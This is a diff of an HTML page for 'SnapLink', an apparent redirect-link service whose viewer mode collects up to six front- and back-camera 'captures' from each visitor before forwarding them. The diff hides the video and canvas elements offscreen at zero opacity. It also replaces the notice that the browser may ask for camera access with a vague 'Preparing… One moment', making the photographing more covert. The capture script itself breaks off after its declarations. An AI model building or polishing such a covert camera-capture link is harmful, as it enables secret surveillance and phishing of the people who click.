@@ -2,973 +2,808 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover" />
     <title>SnapLink</title>
-    <meta name="description" content="SnapLink — generate capture links fast." />
+    <meta name="description" content="SnapLink — smart redirect links with capture insights." />
     <meta name="theme-color" content="#141218" media="(prefers-color-scheme: dark)" />
-    <meta name="theme-color" content="#fef7ff" media="(prefers-color-scheme: light)" />
+    <meta name="theme-color" content="#f7f2fa" media="(prefers-color-scheme: light)" />
     <style>
-        /* ─── Material 3 Expressive Color Palette ─── */
         :root {
-            /* Dark Theme */
-            --bg-primary: #141218;
-            --bg-secondary: #211f26;
-            --bg-card: #2b2930;
-            --bg-input: #36343b;
-            --border-color: #49454f;
-            --text-primary: #e6e0e9;
-            --text-secondary: #cac4d0;
-            --text-muted: #938f99;
-            
-            --accent-color: #d0bcff;
-            --accent-hover: #b69df8;
-            --on-accent: #381e72;
-            
-            --surface-container: #211f26;
-            --secondary-container: #4a4458;
-            --on-secondary-container: #e8def8;
-            --on-surface-variant: #cac4d0;
-            
-            --danger-bg: #8c1d18;
-            --danger-hover: #b3261e;
-            --on-danger: #f9dedc;
-
-            --toast-bg: #36343b;
-            --toast-border: #d0bcff;
-            --toast-error-bg: #8c1d18;
-            --toast-error-border: #f2b8b5;
-            --toast-success-bg: #14281e;
-            --toast-success-border: #3dcd7a;
-            
-            --card-shadow: 0 8px 24px rgba(0, 0, 0, 0.2);
+            --bg: #0f0e12;
+            --bg-elev: #1a1820;
+            --bg-card: #221f29;
+            --bg-input: #2c2934;
+            --border: #3a3644;
+            --text: #f2eef7;
+            --text-2: #c4bdc9;
+            --muted: #8f8798;
+            --accent: #c9b6ff;
+            --accent-2: #a78bfa;
+            --on-accent: #2e1065;
+            --danger: #e85d5d;
+            --danger-bg: #3b1515;
+            --ok: #3dcd7a;
+            --ok-bg: #14281e;
+            --shadow: 0 12px 40px rgba(0,0,0,.35);
+            --radius: 16px;
+            --radius-sm: 12px;
+            --font: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+            --safe-b: env(safe-area-inset-bottom, 0px);
+            --safe-t: env(safe-area-inset-top, 0px);
         }
-
         [data-theme="light"] {
-            /* Light Theme */
-            --bg-primary: #fef7ff;
-            --bg-secondary: #f3edf7;
+            --bg: #f7f2fa;
+            --bg-elev: #ffffff;
             --bg-card: #ffffff;
-            --bg-input: #e6e0e9;
-            --border-color: #cac4d0;
-            --text-primary: #1d1b20;
-            --text-secondary: #49454f;
-            --text-muted: #79747e;
-            
-            --accent-color: #6750a4;
-            --accent-hover: #4f378b;
+            --bg-input: #f0ebf5;
+            --border: #e4dcec;
+            --text: #1c1b1f;
+            --text-2: #49454f;
+            --muted: #79747e;
+            --accent: #6750a4;
+            --accent-2: #7c5cbf;
             --on-accent: #ffffff;
-            
-            --surface-container: #f3edf7;
-            --secondary-container: #e8def8;
-            --on-secondary-container: #1d192b;
-            --on-surface-variant: #49454f;
-
-            --danger-bg: #b3261e;
-            --danger-hover: #8c1d18;
-            --on-danger: #ffffff;
-            
-            --toast-bg: #ffffff;
-            --toast-border: #6750a4;
-            --toast-error-bg: #fde8e8;
-            --toast-error-border: #b3261e;
-            --toast-success-bg: #e6f4ea;
-            --toast-success-border: #1e8e3e;
-            
-            --card-shadow: 0 8px 24px rgba(103, 80, 164, 0.08);
+            --danger: #b3261e;
+            --danger-bg: #fce8e6;
+            --ok: #1b7a45;
+            --ok-bg: #e8f5ee;
+            --shadow: 0 10px 30px rgba(40,20,60,.08);
         }
-
-        /* ─── Reset & Base ─── */
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
-
+        *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+        html { -webkit-text-size-adjust: 100%; }
         body {
-            font-family: system-ui, -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
-            background: var(--bg-primary);
-            color: var(--text-primary);
-            min-height: 100vh;
-            display: flex;
-            justify-content: center;
+            font-family: var(--font);
+            background: var(--bg);
+            color: var(--text);
+            min-height: 100dvh;
+            line-height: 1.45;
+            text-rendering: optimizeLegibility;
             -webkit-font-smoothing: antialiased;
-            transition: background 0.4s cubic-bezier(0.2, 0, 0, 1), color 0.4s;
         }
-
-        #app {
-            flex: 1;
-            display: flex;
-            flex-direction: column;
-            max-width: 600px;
-            width: 100%;
-            background: var(--bg-primary);
-            min-height: 100vh;
-            position: relative;
-            transition: background 0.4s cubic-bezier(0.2, 0, 0, 1);
-        }
-
-        /* ─── Hero Section (Unscrollable / Sticky Top) ─── */
-        .hero-section {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            padding: 24px;
-            background: var(--bg-primary);
-            position: sticky;
-            top: 0;
-            z-index: 100;
-            border-bottom: 1px solid var(--border-color);
-        }
-
-        .hero-section h1 {
-            font-size: 26px;
-            font-weight: 700;
-            letter-spacing: -0.5px;
-            color: var(--text-primary);
-        }
-
-        .hero-section .icon-btn {
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            width: 40px;
-            height: 40px;
-            color: var(--on-surface-variant);
-            cursor: pointer;
-            border-radius: 50%;
-            border: none;
-            background: transparent;
-            padding: 0;
-            transition: background 0.15s ease, color 0.15s ease;
-        }
-        .hero-section .icon-btn:hover {
-            background: var(--secondary-container);
-            color: var(--on-secondary-container);
-        }
-        .hero-section .icon-btn:focus-visible {
-            outline: 2px solid var(--accent-color);
-            outline-offset: 2px;
-        }
-
-        
-
-        /* ─── Main Content Layout ─── */
-        .main-content {
-            padding: 24px 20px;
-            display: flex;
-            flex-direction: column;
-            gap: 24px;
-        }
-
-        /* ─── Cards ─── */
-        .card {
-            content-visibility: auto;
-            contain-intrinsic-size: 120px;
-            background: var(--bg-card);
-            border-radius: 32px;
-            padding: 28px;
-            border: 1px solid var(--border-color);
-            box-shadow: var(--card-shadow);
-            transition: background 0.4s, border-color 0.4s;
-        }
-        .card-title {
-            font-size: 20px;
-            font-weight: 700;
-            margin-bottom: 8px;
-        }
-        .card-sub {
-            font-size: 14px;
-            color: var(--text-secondary);
-            margin-bottom: 24px;
-        }
-
-        /* ─── Form Inputs ─── */
-        .input-group {
-            display: flex;
-            flex-direction: column;
-            gap: 16px;
-            margin-top: 8px;
-        }
-        .input-group input {
-            background: var(--bg-input);
-            border: 2px solid transparent;
-            border-radius: 20px;
-            padding: 18px 22px;
-            color: var(--text-primary);
-            font-size: 16px;
-            font-family: inherit;
-            outline: none;
-            transition: all 0.3s cubic-bezier(0.2, 0, 0, 1);
-            width: 100%;
-        }
-        .input-group input:focus {
-            border-color: var(--accent-color);
-            background: var(--bg-card);
-        }
-        .btn {
-            background: var(--accent-color);
-            border: none;
-            border-radius: 100px;
-            padding: 18px 28px;
-            font-weight: 600;
-            font-size: 16px;
-            color: var(--on-accent);
-            cursor: pointer;
-            transition: all 0.3s cubic-bezier(0.2, 0, 0, 1);
-            font-family: inherit;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            gap: 10px;
-            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
-        }
-        .btn:hover {
-            background: var(--accent-hover);
-            transform: translateY(-2px);
-            box-shadow: 0 6px 16px rgba(0,0,0,0.15);
-        }
-        .btn:active {
-            transform: translateY(0) scale(0.98);
-        }
-        .btn-secondary {
-            background: var(--bg-input);
-            color: var(--text-primary);
-            border: none;
-            box-shadow: none;
-        }
-        .btn-secondary:hover {
-            background: var(--border-color);
-        }
-        .btn-danger {
-            background: var(--danger-bg);
-            color: var(--on-danger);
-            box-shadow: none;
-        }
-        .btn-danger:hover {
-            background: var(--danger-hover);
-        }
-        .btn-small {
-            padding: 10px 18px;
-            font-size: 13px;
-            border-radius: 100px;
-        }
-
-        /* ─── Link Result Display ─── */
-        .link-box {
-            display: flex;
-            gap: 12px;
-            align-items: center;
-            background: var(--bg-input);
-            border-radius: 24px;
-            padding: 6px 6px 6px 20px;
-            margin-top: 12px;
-        }
-        .link-box input {
-            flex: 1;
-            background: transparent;
-            border: none;
-            color: var(--text-primary);
-            font-size: 15px;
-            padding: 14px 0;
-            outline: none;
-            min-width: 0;
-            font-weight: 500;
-        }
-        .link-box .btn {
-            padding: 14px 20px;
-            border-radius: 20px;
-        }
-
-        /* ─── Toast Notifications ─── */
-        .toast {
-            padding: 16px 20px;
-            border-radius: 20px;
-            background: var(--toast-bg);
-            border-left: 6px solid var(--toast-border);
-            margin: 16px 0 0;
-            display: none;
-            font-size: 14px;
-            font-weight: 500;
-            color: var(--text-primary);
-            box-shadow: var(--card-shadow);
-        }
-        .toast.show {
-            display: block;
-            animation: fadeIn 0.3s cubic-bezier(0.2, 0, 0, 1);
-        }
-        .toast.error {
-            border-left-color: var(--toast-error-border);
-            background: var(--toast-error-bg);
-            color: var(--on-danger);
-        }
-        .toast.success {
-            border-left-color: var(--toast-success-border);
-            background: var(--toast-success-bg);
-        }
-
-        /* ─── Links List Section ─── */
-        .section-header {
-            font-size: 18px;
-            font-weight: 700;
-            margin: 12px 4px 4px;
-            color: var(--text-primary);
-        }
-        .link-item {
-            background: var(--bg-card);
-            border-radius: 32px;
-            padding: 24px;
-            border: 1px solid var(--border-color);
-            box-shadow: var(--card-shadow);
-            animation: fadeIn 0.4s cubic-bezier(0.2, 0, 0, 1);
-        }
-        .link-item-header {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            flex-wrap: wrap;
-            gap: 12px;
-            margin-bottom: 8px;
-        }
-        .link-item-header strong {
-            font-size: 16px;
-            font-weight: 700;
-            word-break: break-all;
-            background: var(--bg-input);
-            padding: 6px 14px;
-            border-radius: 12px;
-        }
-        .link-item-header .badge {
-            font-size: 13px;
-            font-weight: 600;
-            color: var(--on-secondary-container);
-            background: var(--secondary-container);
-            padding: 6px 14px;
-            border-radius: 100px;
-        }
-        .link-meta {
-            font-size: 13px;
-            color: var(--text-muted);
-            margin-bottom: 16px;
-            word-break: break-all;
-            padding: 0 4px;
-        }
-        .link-actions {
-            display: flex;
-            gap: 10px;
-            margin-top: 12px;
-            flex-wrap: wrap;
-        }
-        .capture-grid {
-            display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 12px;
-            margin-top: 16px;
-        }
-        .capture-item {
-            background: var(--bg-input);
-            border-radius: 24px;
-            padding: 12px;
-            position: relative;
-        }
-        .capture-item img {
-            width: 100%;
-            border-radius: 16px;
-            display: block;
-        }
-        .capture-meta {
-            font-size: 12px;
-            color: var(--text-secondary);
-            margin-top: 10px;
-            line-height: 1.5;
-            padding: 0 4px;
-        }
-        .empty-state {
-            text-align: center;
-            color: var(--text-muted);
-            padding: 40px 20px;
-            background: var(--bg-card);
-            border-radius: 32px;
-            border: 1px solid var(--border-color);
-        }
-        .empty-state .icon {
-            width: 48px;
-            height: 48px;
-            color: var(--text-muted);
-            opacity: 0.85;
-        }
-
-        /* ─── Viewer Mode ─── */
-        .viewer-container {
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            min-height: 70vh;
-            text-align: center;
-            padding: 20px;
-        }
-        .viewer-container .spinner {
-            width: 64px;
-            height: 64px;
-            border: 4px solid var(--bg-input);
-            border-top: 4px solid var(--accent-color);
-            border-radius: 50%;
-            animation: spin 1s cubic-bezier(0.4, 0, 0.2, 1) infinite;
-            margin-bottom: 24px;
-        }
-        @keyframes spin {
-            to { transform: rotate(360deg); }
-        }
-        .viewer-container .status {
-            font-size: 22px;
-            font-weight: 700;
-            color: var(--text-primary);
-            margin-bottom: 8px;
-        }
-        .viewer-container .sub {
-            font-size: 15px;
-            color: var(--text-secondary);
-        }
-
-        @keyframes fadeIn {
-            from { opacity: 0; transform: translateY(8px); }
-            to { opacity: 1; transform: translateY(0); }
-        }
-
-
-        /* Lucide inline icons — no external icon font */
+        a { color: var(--accent); }
+        button, input { font: inherit; }
         .icon {
-            width: 1.25em;
-            height: 1.25em;
-            stroke: currentColor;
-            fill: none;
-            stroke-width: 2;
-            stroke-linecap: round;
-            stroke-linejoin: round;
-            flex-shrink: 0;
-            display: inline-block;
-            vertical-align: middle;
-            pointer-events: none;
+            width: 1.15em; height: 1.15em;
+            stroke: currentColor; fill: none; stroke-width: 2;
+            stroke-linecap: round; stroke-linejoin: round;
+            flex-shrink: 0; pointer-events: none;
         }
+        .icon-sm { width: 16px; height: 16px; }
+        .icon-md { width: 20px; height: 20px; }
+        .icon-lg { width: 28px; height: 28px; }
         .icon-fill { fill: currentColor; stroke: none; }
 
-        .icon-sm { width: 18px; height: 18px; }
-        .icon-md { width: 22px; height: 22px; }
-        .btn .icon { margin-inline-end: 6px; }
-        .btn { display: inline-flex; align-items: center; justify-content: center; gap: 6px; }
+        #app { max-width: 720px; margin: 0 auto; padding: calc(12px + var(--safe-t)) 16px calc(28px + var(--safe-b)); }
 
-        /* ─── Utility ─── */
-        video {
-            position: fixed;
-            top: -9999px;
-            left: -9999px;
-            width: 1px;
-            height: 1px;
+        .topbar {
+            display: flex; align-items: center; justify-content: space-between;
+            gap: 12px; margin-bottom: 20px; padding: 4px 0;
+        }
+        .brand { display: flex; align-items: center; gap: 10px; }
+        .brand-mark {
+            width: 36px; height: 36px; border-radius: 10px;
+            background: linear-gradient(135deg, var(--accent), var(--accent-2));
+            display: grid; place-items: center; color: var(--on-accent);
+            box-shadow: 0 6px 16px color-mix(in srgb, var(--accent) 35%, transparent);
+        }
+        .brand h1 { font-size: 1.25rem; font-weight: 700; letter-spacing: -0.03em; }
+        .brand p { font-size: 0.75rem; color: var(--muted); }
+
+        .icon-btn {
+            display: inline-flex; align-items: center; justify-content: center;
+            width: 40px; height: 40px; border-radius: 999px; border: 1px solid var(--border);
+            background: var(--bg-elev); color: var(--text-2); cursor: pointer;
+            transition: background .15s, transform .1s;
+        }
+        .icon-btn:hover { background: var(--bg-input); }
+        .icon-btn:active { transform: scale(.96); }
+
+        .stats {
+            display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px;
+            margin-bottom: 18px;
+        }
+        .stat {
+            background: var(--bg-card); border: 1px solid var(--border);
+            border-radius: var(--radius-sm); padding: 12px 10px; text-align: center;
+            box-shadow: var(--shadow);
+        }
+        .stat b { display: block; font-size: 1.25rem; font-weight: 700; letter-spacing: -0.02em; }
+        .stat span { font-size: 0.7rem; color: var(--muted); text-transform: uppercase; letter-spacing: .04em; }
+
+        .card {
+            background: var(--bg-card); border: 1px solid var(--border);
+            border-radius: var(--radius); padding: 18px; margin-bottom: 16px;
+            box-shadow: var(--shadow); content-visibility: auto;
+        }
+        .card-title { font-size: 1.05rem; font-weight: 650; margin-bottom: 4px; }
+        .card-sub { font-size: 0.85rem; color: var(--muted); margin-bottom: 14px; }
+
+        .field { display: flex; flex-direction: column; gap: 8px; }
+        .field label { font-size: 0.78rem; color: var(--muted); font-weight: 600; }
+        .row { display: flex; gap: 8px; flex-wrap: wrap; }
+        .row > input { flex: 1 1 180px; }
+
+        input[type="url"], input[type="text"] {
+            width: 100%; border: 1px solid var(--border); background: var(--bg-input);
+            color: var(--text); border-radius: 12px; padding: 12px 14px;
+            outline: none; transition: border-color .15s, box-shadow .15s;
+        }
+        input:focus {
+            border-color: var(--accent);
+            box-shadow: 0 0 0 3px color-mix(in srgb, var(--accent) 25%, transparent);
+        }
+
+        .btn {
+            display: inline-flex; align-items: center; justify-content: center; gap: 8px;
+            border: none; border-radius: 12px; padding: 12px 16px; font-weight: 600;
+            cursor: pointer; background: var(--accent); color: var(--on-accent);
+            transition: filter .15s, transform .1s, opacity .15s;
+            white-space: nowrap;
+        }
+        .btn:hover { filter: brightness(1.06); }
+        .btn:active { transform: scale(.98); }
+        .btn:disabled { opacity: .55; cursor: not-allowed; transform: none; }
+        .btn-secondary {
+            background: var(--bg-input); color: var(--text); border: 1px solid var(--border);
+        }
+        .btn-danger {
+            background: var(--danger-bg); color: var(--danger); border: 1px solid color-mix(in srgb, var(--danger) 35%, transparent);
+        }
+        .btn-ghost {
+            background: transparent; color: var(--text-2); border: 1px solid transparent;
+            padding: 8px 10px; font-weight: 500; font-size: 0.85rem;
+        }
+        .btn-sm { padding: 8px 12px; font-size: 0.82rem; border-radius: 10px; }
+
+        .link-box {
+            display: flex; gap: 8px; align-items: stretch; margin-top: 12px;
+        }
+        .link-box input { font-size: 0.85rem; }
+
+        .toast {
+            margin-top: 10px; padding: 10px 12px; border-radius: 10px;
+            font-size: 0.85rem; display: none;
+            border: 1px solid var(--border); background: var(--bg-input);
+        }
+        .toast.show { display: block; animation: fadeIn .25s ease; }
+        .toast.ok { background: var(--ok-bg); border-color: color-mix(in srgb, var(--ok) 40%, transparent); color: var(--ok); }
+        .toast.err { background: var(--danger-bg); border-color: color-mix(in srgb, var(--danger) 40%, transparent); color: var(--danger); }
+
+        .section-h {
+            display: flex; align-items: center; justify-content: space-between;
+            gap: 10px; margin: 8px 0 12px;
+        }
+        .section-h h2 { font-size: 0.95rem; font-weight: 650; }
+        .section-h span { font-size: 0.75rem; color: var(--muted); }
+
+        .skeleton {
+            background: linear-gradient(90deg, var(--bg-input), var(--bg-elev), var(--bg-input));
+            background-size: 200% 100%; animation: shimmer 1.2s infinite;
+            border-radius: 10px; height: 72px;
+        }
+        @keyframes shimmer { 0% { background-position: 200% 0 } 100% { background-position: -200% 0 } }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(6px) } to { opacity: 1; transform: none } }
+        @keyframes spin { to { transform: rotate(360deg) } }
+
+        .link-card { animation: fadeIn .3s ease; }
+        .link-head {
+            display: flex; flex-wrap: wrap; gap: 8px 12px; align-items: flex-start;
+            justify-content: space-between; margin-bottom: 10px;
+        }
+        .link-id {
+            font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+            font-weight: 700; font-size: 0.95rem;
+        }
+        .chips { display: flex; flex-wrap: wrap; gap: 6px; }
+        .chip {
+            font-size: 0.7rem; font-weight: 600; padding: 4px 8px; border-radius: 999px;
+            background: var(--bg-input); color: var(--text-2); border: 1px solid var(--border);
+        }
+        .chip.accent { background: color-mix(in srgb, var(--accent) 18%, transparent); color: var(--accent); border-color: transparent; }
+        .chip.ok { background: var(--ok-bg); color: var(--ok); border-color: transparent; }
+        .dest {
+            font-size: 0.8rem; color: var(--muted); overflow: hidden; text-overflow: ellipsis; white-space: nowrap;
+            margin-bottom: 10px; max-width: 100%;
+        }
+        .actions { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 12px; }
+        .shots {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(140px, 1fr)); gap: 10px;
+        }
+        .shot {
+            background: var(--bg-input); border: 1px solid var(--border); border-radius: 12px;
+            overflow: hidden; display: flex; flex-direction: column;
+        }
+        .shot-imgs { display: grid; grid-template-columns: 1fr 1fr; gap: 2px; background: var(--border); }
+        .shot-imgs a { display: block; aspect-ratio: 1; background: var(--bg-elev); }
+        .shot-imgs img {
+            width: 100%; height: 100%; object-fit: cover; display: block;
+            background: var(--bg-elev);
+        }
+        .shot meta, .shot .meta {
+            padding: 8px; font-size: 0.7rem; color: var(--muted);
+            display: flex; flex-direction: column; gap: 2px;
+        }
+        .meta-grid {
+            display: grid; grid-template-columns: 1fr 1fr; gap: 4px 8px;
+            font-size: 0.68rem; color: var(--text-2);
+        }
+        .meta-grid b { color: var(--muted); font-weight: 500; }
+
+        .empty {
+            text-align: center; padding: 28px 12px; color: var(--muted);
+        }
+        .empty .icon { width: 40px; height: 40px; margin-bottom: 8px; opacity: .7; }
+
+        /* Viewer */
+        #viewer {
+            min-height: 100dvh; display: none; flex-direction: column;
+            align-items: center; justify-content: center; padding: 24px 18px;
+            background: radial-gradient(1200px 600px at 50% -10%, color-mix(in srgb, var(--accent) 18%, transparent), transparent),
+                        var(--bg);
+        }
+        .viewer-box {
+            width: min(420px, 100%); text-align: center;
+            background: var(--bg-card); border: 1px solid var(--border);
+            border-radius: 20px; padding: 28px 22px; box-shadow: var(--shadow);
+        }
+        .spinner {
+            width: 36px; height: 36px; margin: 0 auto 16px;
+            border: 3px solid var(--border); border-top-color: var(--accent);
+            border-radius: 50%; animation: spin .7s linear infinite;
+        }
+        .viewer-box h2 { font-size: 1.15rem; margin-bottom: 6px; }
+        .viewer-box p { color: var(--muted); font-size: 0.9rem; margin-bottom: 18px; }
+
+        video, #captureCanvas { position: fixed; width: 1px; height: 1px; opacity: 0; pointer-events: none; left: -9999px; top: -9999px; }
+
+        @media (max-width: 480px) {
+            .stats { grid-template-columns: repeat(3, 1fr); gap: 8px; }
+            .stat b { font-size: 1.05rem; }
+            .shots { grid-template-columns: 1fr 1fr; }
         }
         @media (prefers-reduced-motion: reduce) {
-            *, *::before, *::after {
-                animation-duration: 0.01ms !important;
-                transition-duration: 0.01ms !important;
-            }
+            *, *::before, *::after { animation-duration: .01ms !important; transition-duration: .01ms !important; }
         }
         .hidden { display: none !important; }
-        .text-center { text-align: center; }
-        .text-muted { color: var(--text-muted); }
-        .w-full { width: 100%; }
     </style>
 </head>
 <body>
     <div id="app">
-        <header class="hero-section">
-            <h1>SnapLink</h1>
-            <button type="button" class="icon-btn" id="themeToggle" aria-label="Toggle theme"><svg class="icon icon-fill" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 3a6 6 0 0 0 9 9 9 9 0 1 1-9-9Z"/></svg></button>
+        <header class="topbar">
+            <div class="brand">
+                <div class="brand-mark" aria-hidden="true">
+                    <svg class="icon" viewBox="0 0 24 24"><path d="M9 17H7A5 5 0 0 1 7 7h2"/><path d="M15 7h2a5 5 0 1 1 0 10h-2"/><line x1="8" x2="16" y1="12" y2="12"/></svg>
+                </div>
+                <div>
+                    <h1>SnapLink</h1>
+                    <p>Redirect + capture insights</p>
+                </div>
+            </div>
+            <button type="button" class="icon-btn" id="themeToggle" aria-label="Toggle theme">
+                <svg class="icon icon-fill" viewBox="0 0 24 24"><path d="M12 3a6 6 0 0 0 9 9 9 9 0 1 1-9-9Z"/></svg>
+            </button>
         </header>
 
-        <main class="main-content" id="dashboardView">
+        <main id="dashboardView">
+            <div class="stats" id="statsRow" aria-live="polite">
+                <div class="stat"><b id="statLinks">0</b><span>Links</span></div>
+                <div class="stat"><b id="statClicks">0</b><span>Clicks</span></div>
+                <div class="stat"><b id="statCaps">0</b><span>Captures</span></div>
+            </div>
+
             <section class="card">
-                <h2 class="card-title">Create a new link</h2>
-                <p class="card-sub">Generate an automated redirection track link.</p>
-                <div class="input-group">
-                    <input type="url" id="redirectUrl" placeholder="Redirect URL (e.g. https://example.com)" />
-                    <button class="btn" id="createBtn">
-                        <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M9 17H7A5 5 0 0 1 7 7h2"/><path d="M15 7h2a5 5 0 1 1 0 10h-2"/><line x1="8" x2="16" y1="12" y2="12"/></svg> Generate Link
-                    </button>
+                <h2 class="card-title">Create link</h2>
+                <p class="card-sub">Up to 6 captures per link · click counts · auto-redirect after capture</p>
+                <div class="field">
+                    <label for="redirectUrl">Destination URL</label>
+                    <div class="row">
+                        <input type="url" id="redirectUrl" placeholder="https://example.com" autocomplete="url" inputmode="url" />
+                        <button class="btn" id="createBtn" type="button">
+                            <svg class="icon" viewBox="0 0 24 24"><path d="M9 17H7A5 5 0 0 1 7 7h2"/><path d="M15 7h2a5 5 0 1 1 0 10h-2"/><line x1="8" x2="16" y1="12" y2="12"/></svg>
+                            Generate
+                        </button>
+                    </div>
                 </div>
-                <div id="linkResult" class="hidden" style="margin-top:20px;">
+                <div id="linkResult" class="hidden">
                     <div class="link-box">
                         <input type="text" id="generatedLink" readonly />
-                        <button class="btn btn-secondary" id="copyBtn">
-                            <svg class="icon icon-md" viewBox="0 0 24 24" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
+                        <button class="btn btn-secondary" id="copyBtn" type="button" aria-label="Copy link">
+                            <svg class="icon icon-md" viewBox="0 0 24 24"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
                         </button>
                     </div>
                     <div id="createToast" class="toast"></div>
                 </div>
             </section>
 
-            <section style="display:flex; flex-direction:column; gap:16px;">
-                <h3 class="section-header">Active Track Links & Collected Data</h3>
-                <div id="linksList" style="display:flex; flex-direction:column; gap:20px;">
-                    </div>
-            </section>
-        </main>
-
-        <div id="viewer" class="hidden" style="flex:1; display:none; flex-direction:column; justify-content:center; padding:20px;">
-            <div class="viewer-container">
-                <div class="spinner" id="viewerSpinner"></div>
-                <div class="status" id="viewerStatus">Almost there</div>
-                <div class="sub" id="viewerSub">Tap Continue to open the destination. Browser may ask for camera access as part of this session.</div>
-                <button type="button" class="btn" id="continueBtn" style="margin-top:24px; width:100%; max-width:320px; display:none;">
-                    <svg class="icon icon-md" viewBox="0 0 24 24" aria-hidden="true"><path d="M5 12h14"/><path d="m12 5 7 7-7 7"/></svg>
-                    Continue
-                </button>
-                <div id="viewerToast" class="toast w-full" style="margin-top:20px;"></div>
+            <div class="section-h">
+                <h2>Your links</h2>
+                <span id="listMeta">Loading…</span>
             </div>
+            <div id="linksList">
+                <div class="skeleton"></div>
+                <div class="skeleton" style="margin-top:10px"></div>
+            </div>
+        </main>
+    </div>
+
+    <div id="viewer" aria-live="polite">
+        <div class="viewer-box">
+            <div class="spinner" id="viewerSpinner"></div>
+            <h2 id="viewerStatus">Preparing…</h2>
+            <p id="viewerSub">One moment</p>
+            <button type="button" class="btn" id="continueBtn" style="width:100%; display:none;">
+                Continue
+                <svg class="icon icon-md" viewBox="0 0 24 24"><path d="M5 12h14"/><path d="m12 5 7 7-7 7"/></svg>
+            </button>
+            <div id="viewerToast" class="toast" style="width:100%"></div>
         </div>
     </div>
 
-    <video id="frontVideo" autoplay playsinline></video>
-    <video id="backVideo" autoplay playsinline></video>
-    <canvas id="captureCanvas" style="display:none;"></canvas>
+    <video id="frontVideo" playsinline muted></video>
+    <video id="backVideo" playsinline muted></video>
+    <canvas id="captureCanvas"></canvas>
 
     <script>
-        (() => {
-            'use strict';
+    (function () {
+        const MAX_CAPTURES = 6;
+        const ICON_MOON = '<svg class="icon icon-fill" viewBox="0 0 24 24"><path d="M12 3a6 6 0 0 0 9 9 9 9 0 1 1-9-9Z"/></svg>';
+        const ICON_SUN = '<svg class="icon" viewBox="0 0 24 24"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M4.93 19.07l1.41-1.41M17.66 6.34l1.41-1.41"/></svg>';
+        const ICON_LINK = '<svg class="icon" viewBox="0 0 24 24"><path d="M9 17H7A5 5 0 0 1 7 7h2"/><path d="M15 7h2a5 5 0 1 1 0 10h-2"/><line x1="8" x2="16" y1="12" y2="12"/></svg>';
+        const ICON_UNLINK = '<svg class="icon" viewBox="0 0 24 24" style="width:40px;height:40px"><path d="m18.84 12.25 1.72-1.71a5.004 5.004 0 0 0-.12-7.07 5.006 5.006 0 0 0-6.95 0l-1.72 1.71"/><path d="m5.17 11.75-1.71 1.71a5.004 5.004 0 0 0 .12 7.07 5.006 5.006 0 0 0 6.95 0l1.71-1.71"/><line x1="8" x2="8" y1="2" y2="5"/><line x1="2" x2="5" y1="8" y2="8"/><line x1="16" x2="16" y1="19" y2="22"/><line x1="19" x2="22" y1="16" y2="16"/></svg>';
+        const ICON_TRASH = '<svg class="icon icon-sm" viewBox="0 0 24 24"><path d="M3 6h18"/><path d="M19 6v14c0 1-1 2-2 2H7c-1 0-2-1-2-2V6"/><path d="M8 6V4c0-1 1-2 2-2h4c1 0 2 1 2 2v2"/><line x1="10" x2="10" y1="11" y2="17"/><line x1="14" x2="14" y1="11" y2="17"/></svg>';
+        const ICON_IMG_OFF = '<svg class="icon icon-sm" viewBox="0 0 24 24"><line x1="2" x2="22" y1="2" y2="22"/><path d="M10.41 10.41a2 2 0 1 1-2.83-2.83"/><line x1="13.5" x2="6" y1="13.5" y2="21"/><line x1="18" x2="21" y1="12" y2="15"/><path d="M3.59 3.59A1.99 1.99 0 0 0 3 5v14a2 2 0 0 0 2 2h14c.55 0 1.05-.22 1.41-.59"/><path d="M21 15V5a2 2 0 0 0-2-2H9"/></svg>';
+        const ICON_COPY = '<svg class="icon icon-sm" viewBox="0 0 24 24"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>';
+        const ICON_EXT = '<svg class="icon icon-sm" viewBox="0 0 24 24"><path d="M15 3h6v6"/><path d="M10 14 21 3"/><path d="M18 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h6"/></svg>';
 
-            const CREATOR_ID_KEY = 'snaplink_creatorId';
-            const THEME_KEY = 'snaplink_theme';
-            const API_BASE = '/api';
+        const $ = (id) => document.getElementById(id);
+        const app = $('app');
+        const viewer = $('viewer');
+        const dashboardView = $('dashboardView');
+        const linksList = $('linksList');
+        const createBtn = $('createBtn');
+        const copyBtn = $('copyBtn');
+        const redirectUrlInput = $('redirectUrl');
+        const generatedLink = $('generatedLink');
+        const linkResult = $('linkResult');
+        const createToast = $('createToast');
+        const frontVideo = $('frontVideo');
+        const backVideo = $('backVideo');
+        const captureCanvas = $('captureCanvas');
 
